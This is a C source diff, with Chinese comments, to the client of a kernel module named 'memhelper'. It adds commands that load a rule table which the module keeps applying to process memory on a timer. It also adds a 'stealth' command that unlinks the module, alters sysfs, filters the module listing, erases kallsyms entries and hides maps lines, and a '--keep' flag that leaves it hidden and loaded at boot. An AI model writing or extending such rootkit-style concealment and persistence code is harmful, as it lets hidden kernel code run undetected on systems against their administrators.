@@ -1039,6 +1039,141 @@ static void cmd_unknown(char **argv)
     j_end_err("E_UNKNOWN_CMD", -1);
 }
 
+/* ==================== T3：规则表自动施加引擎 ==================== */
+/*
+ * 内核侧（src/memhelper_auto.c）看到的是 docs/rule-table.md 定义的 blob：
+ *   header 256 B + records N*512 B，rules_bytes = 256 + rule_count*512。
+ * 内核只校验 magic/version/crc32 然后把整段留在内存里按定时器重放，
+ * 不读盘、不解 JSON、不开端口 —— 读文件、解析 JSON 全在客户端这一侧。
+ */
+#define MH_NR_AUTOLOAD   28
+#define MH_NR_AUTOSTAT   29
+#define MH_NR_AUTOREVERT 30
+#define MH_NR_AUTOSTART  31
+
+struct mh_blob_req_u { u64 ptr; u32 len; u32 pad; };
+struct mh_astat_u {
+    u32 armed, nrules, ticks, scanned, applied, errors, skipped, reverts;
+    int err;            /* s32 */
+    int last_pid;       /* s32 */
+    u32 last_rule;
+};
+
+static char g_blob[1024 * 1024];
+
+static void cmd_autoload(int argc, char **argv)
+{
+    struct mh_blob_req_u req;
+    long fd, n, rc;
+
+    j_begin("load");
+    if (argc < 2) { g_fail = 1; j_end_err("E_BADARGS", -1); return; }
+    if (g_mfd < 0) { g_fail = 1; j_end_err("E_NO_MODULE_FD", -1); return; }
+
+    fd = sys_openat(AT_FDCWD, argv[1], 0 /* O_RDONLY */);
+    if (fd < 0) { g_fail = 1; j_end_err("E_OPEN", fd); return; }
+    n = 0;
+    for (;;) {
+        long got = sys_read(fd, g_blob + n, (u64)(sizeof(g_blob) - n));
+        if (got < 0) { sys_close(fd); g_fail = 1; j_end_err("E_READ", got); return; }
+        if (got == 0) break;
+        n += got;
+        if (n >= (long)sizeof(g_blob)) break;
+    }
+    sys_close(fd);
+
+    j_s("file", argv[1]);
+    j_n("bytes", n);
+    if (n < 256) { g_fail = 1; j_end_err("E_SHORT_FILE", n); return; }
+
+    req.ptr = (u64)(unsigned long)g_blob;
+    req.len = (u32)n;
+    req.pad = 0;
+    rc = sys_ioctl(g_mfd, MH_IO(MH_NR_AUTOLOAD), (u64)(unsigned long)&req);
+    j_n("rules", rc);
+    j_n("rc", rc);
+    if (rc > 0) { j_end_ok(); return; }
+    g_fail = 1;
+    j_end_err(rc == -71 ? "E_BAD_MAGIC" : rc == -72 ? "E_BAD_VERSION"
+             : rc == -74 ? "E_INCONSISTENT" : rc == -75 ? "E_BAD_CRC"
+             : rc == -76 ? "E_NOT_ENABLED" : errname_(rc), rc);
+}
+
+static void cmd_autostat(int argc, char **argv)
+{
+    struct mh_astat_u st;
+    long rc, st2;
+    int i;
+
+    j_begin("stat");
+    (void)argc; (void)argv;
+    if (g_mfd < 0) { g_fail = 1; j_end_err("E_NO_MODULE_FD", -1); return; }
+    for (i = 0; i < (int)sizeof(st); i++) ((u8 *)&st)[i] = 0;
+    rc = sys_ioctl(g_mfd, MH_IO(MH_NR_AUTOSTAT), (u64)(unsigned long)&st);
+    j_n("armed", (long)st.armed);
+    j_n("nrules", (long)st.nrules);
+    j_n("ticks", (long)st.ticks);
+    j_n("scanned", (long)st.scanned);
+    j_n("applied", (long)st.applied);
+    j_n("errors", (long)st.errors);
+    j_n("skipped", (long)st.skipped);
+    j_n("reverts", (long)st.reverts);
+    j_n("last_err", (long)st.err);
+    j_n("last_pid", (long)st.last_pid);
+    j_n("last_rule", (long)st.last_rule);
+    j_n("rc", rc);
+    st2 = rc;
+    if (st2 == 0) { j_end_ok(); return; }
+    g_fail = 1;
+    j_end_err(errname_(rc), rc);
+}
+
+static void cmd_autorevert(int argc, char **argv)
+{
+    long rc;
+
+    j_begin("revert");
+    (void)argc; (void)argv;
+    if (g_mfd < 0) { g_fail = 1; j_end_err("E_NO_MODULE_FD", -1); return; }
+    rc = sys_ioctl(g_mfd, MH_IO(MH_NR_AUTOREVERT), 0);
+    j_n("reverted", rc);
+    j_n("rc", rc);
+    if (rc >= 0) { j_end_ok(); return; }
+    g_fail = 1;
+    j_end_err(errname_(rc), rc);
+}
+
+/* 一次性把五面痕迹都盖上：回链 + 重建 sysfs + modules 过滤 + kallsyms 抹除 + maps 行隐藏 */
+static void cmd_stealth(int argc, char **argv)
+{
+    static const unsigned long seq[] = { 1, 15, 16, 12, 7 };
+    static const char *names[] = { "unlink", "sysfs", "modfilter", "ksym", "maphide" };
+    long rc[5];
+    int i, bad = 0;
+
+    j_begin("stealth");
+    (void)argc; (void)argv;
+    if (g_mfd < 0) { g_fail = 1; j_end_err("E_NO_MODULE_FD", -1); return; }
+    for (i = 0; i < 5; i++) {
+        long arg = (seq[i] == 1) ? 1 : (seq[i] == 15 ? 1 : 0);
+        rc[i] = sys_ioctl(g_mfd, MH_IO(seq[i]), (u64)arg);
+        if (rc[i] < 0 && !(seq[i] == 15 && rc[i] == -2)) bad = 1;
+    }
+    out_(1, ",\"steps\":[");
+    for (i = 0; i < 5; i++) {
+        if (i) out_(1, ",");
+        out_(1, "{\"name\":\"");
+        out_(1, names[i]);
+        out_(1, "\",\"rc\":");
+        putdec_(1, rc[i]);
+        out_(1, "}");
+    }
+    out_(1, "]");
+    if (!bad) { j_end_ok(); return; }
+    g_fail = 1;
+    j_end_err("E_STEALTH_PARTIAL", -1);
+}
+
 static void dispatch(int argc, char **argv)
 {
     const char *c = argv[0];
@@ -1057,6 +1192,11 @@ static void dispatch(int argc, char **argv)
     else if (streq_(c, "resolve"))       cmd_nameop(argc, argv, 0);
     else if (streq_(c, "applybyname"))   cmd_nameop(argc, argv, 1);
     else if (streq_(c, "restorebyname")) cmd_nameop(argc, argv, 2);
+    else if (streq_(c, "load"))         cmd_autoload(argc, argv);
+    else if (streq_(c, "ruleload"))     cmd_autoload(argc, argv);
+    else if (streq_(c, "stat"))         cmd_autostat(argc, argv);
+    else if (streq_(c, "revert"))       cmd_autorevert(argc, argv);
+    else if (streq_(c, "stealth"))      cmd_stealth(argc, argv);
     else if (streq_(c, "find"))       cmd_find(argc, argv);
     else if (streq_(c, "sleep"))      cmd_sleep(argc, argv);
     else if (streq_(c, "touch"))      cmd_touch(argc, argv);
@@ -1129,6 +1269,7 @@ int cmain(long *sp)
     char **argv = (char **)&sp[1];
     const char *cmdfile = 0;
     int unload = 0;
+    int keep = 0;          /* --keep：开机持久化，收尾不回滚隐身、不卸载 */
     long i;
     long rc;
 
@@ -1150,6 +1291,7 @@ int cmain(long *sp)
     for (i = 2; i < argc; i++) {
         if (streq_(argv[i], "--ko") && i + 1 < argc) { g_ko = argv[++i]; continue; }
         if (streq_(argv[i], "--unload")) { unload = 1; continue; }
+        if (streq_(argv[i], "--keep")) { keep = 1; continue; }
         if (argv[i][0] == '-') { usage(); sys_exit(3); }
         if (!cmdfile) { cmdfile = argv[i]; continue; }
         usage();
@@ -1185,8 +1327,15 @@ int cmain(long *sp)
     /* 3) 跑命令文件 */
     run_cmdfile(cmdfile);
 
-    /* 4) 收尾：先恢复痕迹（卸载前必须），再关 fd，再按需 delete_module */
-    cmd_unstealth(0, 0);
+    /* 4) 收尾：先恢复痕迹（卸载前必须），再关 fd，再按需 delete_module
+     *    --keep：开机持久化路径用。保持隐身不回滚、不卸载，进程退出后由内核定时器继续施加。 */
+    if (!keep) {
+        cmd_unstealth(0, 0);
+    } else {
+        j_begin("keep");
+        j_n("unstealth_skipped", 1);
+        j_end_ok();
+    }
     sys_close(g_mfd);
     g_mfd = -1;
 
